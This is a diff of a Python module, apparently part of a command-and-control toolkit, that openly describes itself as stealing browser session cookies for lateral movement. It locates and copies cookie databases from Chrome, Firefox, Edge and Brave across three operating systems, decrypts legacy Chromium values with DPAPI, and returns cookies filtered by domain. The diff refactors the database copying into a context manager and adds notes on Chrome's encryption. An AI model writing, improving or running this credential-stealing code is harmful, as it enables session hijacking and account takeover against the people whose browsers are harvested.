@@ -1,14 +1,33 @@
 """Browser cookie extraction — steal session cookies for lateral movement.
 Supports Chrome, Firefox, Edge, Brave across Linux, macOS, Windows.
-Cookies can be replayed directly without needing plaintext passwords.
+
+Firefox stores cookie values in plaintext. Chromium-family cookie values are
+decrypted with DPAPI on Windows for legacy blobs; on Linux and macOS they are
+returned base64-encoded because the key derivation is not implemented.
 """
 
-import os
-import sys
-import sqlite3
-import shutil
-import tempfile
 import base64
+import os
+import shutil
+import sqlite3
+import sys
+import tempfile
+from collections.abc import Iterator
+from contextlib import contextmanager
+from typing import Any
+
+
+@contextmanager
+def _snapshot_db(db_path: str) -> Iterator[sqlite3.Connection]:
+    """Copy a SQLite DB into a private temp dir; close and remove it on exit."""
+    with tempfile.TemporaryDirectory(prefix="c2_cookies_") as workdir:
+        copy_path = os.path.join(workdir, os.path.basename(db_path))
+        shutil.copy2(db_path, copy_path)
+        conn = sqlite3.connect(copy_path)
+        try:
+            yield conn
+        finally:
+            conn.close()
 
 
 def run(args: list[str]) -> str:
@@ -48,10 +67,15 @@ def run(args: list[str]) -> str:
         return f"Unknown method: {method}"
 
 
-def harvest_all(domain_filter: str = None) -> str:
+def _has_cookies(output: str) -> bool:
+    """Whether a harvest result contains cookies rather than an empty response."""
+    return bool(output) and not output.startswith(("No ", "Unsupported platform"))
+
+
+def harvest_all(domain_filter: str | None = None) -> str:
     """Extract cookies from all supported browsers."""
     results = []
-    
+
     for name, func in [
         ("Chrome", harvest_chrome),
         ("Firefox", harvest_firefox),
@@ -60,14 +84,14 @@ def harvest_all(domain_filter: str = None) -> str:
     ]:
         try:
             output = func(domain_filter=domain_filter)
-            if output and "No " not in output:
+            if _has_cookies(output):
                 results.append(f"=== {name} ===\n{output}")
         except Exception as e:
             results.append(f"=== {name} === ERROR: {e}")
-    
+
     if not results:
         return "No cookies found in any browser"
-    
+
     return "\n\n".join(results)
 
 
@@ -85,7 +109,13 @@ def _decrypt_chrome_cookie_linux(encrypted_value: bytes) -> str:
 
 
 def _decrypt_chrome_cookie_windows(encrypted_value: bytes) -> str:
-    """Decrypt Chrome cookie on Windows (uses DPAPI)."""
+    """Decrypt a legacy Windows Chrome cookie blob with DPAPI.
+
+    Modern Chrome encrypts cookie values with AES-GCM using a key stored in
+    `Local State` (itself DPAPI-protected), so this direct call only applies to
+    older DPAPI blobs. Anything it cannot decrypt falls back to base64 of the
+    ciphertext.
+    """
     try:
         import ctypes
         import ctypes.wintypes
@@ -118,7 +148,7 @@ def _decrypt_chrome_cookie_windows(encrypted_value: bytes) -> str:
     return base64.b64encode(encrypted_value).decode()
 
 
-def harvest_chrome(domain_filter: str = None) -> str:
+def harvest_chrome(domain_filter: str | None = None) -> str:
     """Extract Chrome/Chromium cookies."""
     if sys.platform == "linux":
         candidates = [
@@ -143,23 +173,16 @@ def harvest_chrome(domain_filter: str = None) -> str:
             continue
         
         try:
-            copy_path = os.path.join(tempfile.gettempdir(), "cookies_copy")
-            shutil.copy2(db_path, copy_path)
-            
-            conn = sqlite3.connect(copy_path)
-            
             query = "SELECT host_key, name, encrypted_value, expires_utc, is_secure FROM cookies"
             params = []
-            
+
             if domain_filter:
                 query += " WHERE host_key LIKE ?"
                 params.append(f"%{domain_filter}%")
-            
-            cursor = conn.execute(query, params)
-            rows = cursor.fetchall()
-            conn.close()
-            os.unlink(copy_path)
-            
+
+            with _snapshot_db(db_path) as conn:
+                rows = conn.execute(query, params).fetchall()
+
             if not rows:
                 continue
             
@@ -185,7 +208,7 @@ def harvest_chrome(domain_filter: str = None) -> str:
     return "No Chrome/Chromium Cookies database found"
 
 
-def harvest_firefox(domain_filter: str = None) -> str:
+def harvest_firefox(domain_filter: str | None = None) -> str:
     """Extract Firefox cookies."""
     if sys.platform == "linux":
         profile_dir = os.path.expanduser("~/.mozilla/firefox")
@@ -200,35 +223,28 @@ def harvest_firefox(domain_filter: str = None) -> str:
     if not os.path.isdir(profile_dir):
         return "No Firefox profile directory found"
     
-    found_cookies = []
-    
+    found_cookies: list[tuple[str, list[tuple[Any, ...]] | str]] = []
+
     for profile in os.listdir(profile_dir):
         cookies_path = os.path.join(profile_dir, profile, "cookies.sqlite")
-        
+
         if not os.path.isfile(cookies_path):
             continue
-        
+
         try:
-            copy_path = os.path.join(tempfile.gettempdir(), "ff_cookies_copy")
-            shutil.copy2(cookies_path, copy_path)
-            
-            conn = sqlite3.connect(copy_path)
-            
             query = "SELECT host, name, value, expiry, isSecure FROM moz_cookies"
             params = []
-            
+
             if domain_filter:
                 query += " WHERE host LIKE ?"
                 params.append(f"%{domain_filter}%")
-            
-            cursor = conn.execute(query, params)
-            rows = cursor.fetchall()
-            conn.close()
-            os.unlink(copy_path)
-            
+
+            with _snapshot_db(cookies_path) as conn:
+                rows = conn.execute(query, params).fetchall()
+
             if rows:
                 found_cookies.append((profile, rows))
-        
+
         except Exception as e:
             found_cookies.append((profile, f"ERROR: {e}"))
     
@@ -248,7 +264,7 @@ def harvest_firefox(domain_filter: str = None) -> str:
     return "\n".join(lines)
 
 
-def harvest_edge(domain_filter: str = None) -> str:
+def harvest_edge(domain_filter: str | None = None) -> str:
     """Extract Edge cookies (Chromium-based, same format as Chrome)."""
     if sys.platform == "win32":
         local = os.environ.get("LOCALAPPDATA", "")
@@ -264,23 +280,16 @@ def harvest_edge(domain_filter: str = None) -> str:
         return "No Edge Cookies database found"
     
     try:
-        copy_path = os.path.join(tempfile.gettempdir(), "edge_cookies_copy")
-        shutil.copy2(db_path, copy_path)
-        
-        conn = sqlite3.connect(copy_path)
-        
         query = "SELECT host_key, name, encrypted_value, expires_utc, is_secure FROM cookies"
         params = []
-        
+
         if domain_filter:
             query += " WHERE host_key LIKE ?"
             params.append(f"%{domain_filter}%")
-        
-        cursor = conn.execute(query, params)
-        rows = cursor.fetchall()
-        conn.close()
-        os.unlink(copy_path)
-        
+
+        with _snapshot_db(db_path) as conn:
+            rows = conn.execute(query, params).fetchall()
+
         if not rows:
             return "No Edge cookies found"
         
@@ -302,7 +311,7 @@ def harvest_edge(domain_filter: str = None) -> str:
         return f"Edge cookie harvest failed: {e}"
 
 
-def harvest_brave(domain_filter: str = None) -> str:
+def harvest_brave(domain_filter: str | None = None) -> str:
     """Extract Brave cookies (Chromium-based, same format as Chrome)."""
     if sys.platform == "linux":
         db_path = os.path.expanduser("~/.config/BraveSoftware/Brave-Browser/Default/Cookies")
@@ -318,23 +327,16 @@ def harvest_brave(domain_filter: str = None) -> str:
         return "No Brave Cookies database found"
     
     try:
-        copy_path = os.path.join(tempfile.gettempdir(), "brave_cookies_copy")
-        shutil.copy2(db_path, copy_path)
-        
-        conn = sqlite3.connect(copy_path)
-        
         query = "SELECT host_key, name, encrypted_value, expires_utc, is_secure FROM cookies"
         params = []
-        
+
         if domain_filter:
             query += " WHERE host_key LIKE ?"
             params.append(f"%{domain_filter}%")
-        
-        cursor = conn.execute(query, params)
-        rows = cursor.fetchall()
-        conn.close()
-        os.unlink(copy_path)
-        
+
+        with _snapshot_db(db_path) as conn:
+            rows = conn.execute(query, params).fetchall()
+
         if not rows:
             return "No Brave cookies found"
         
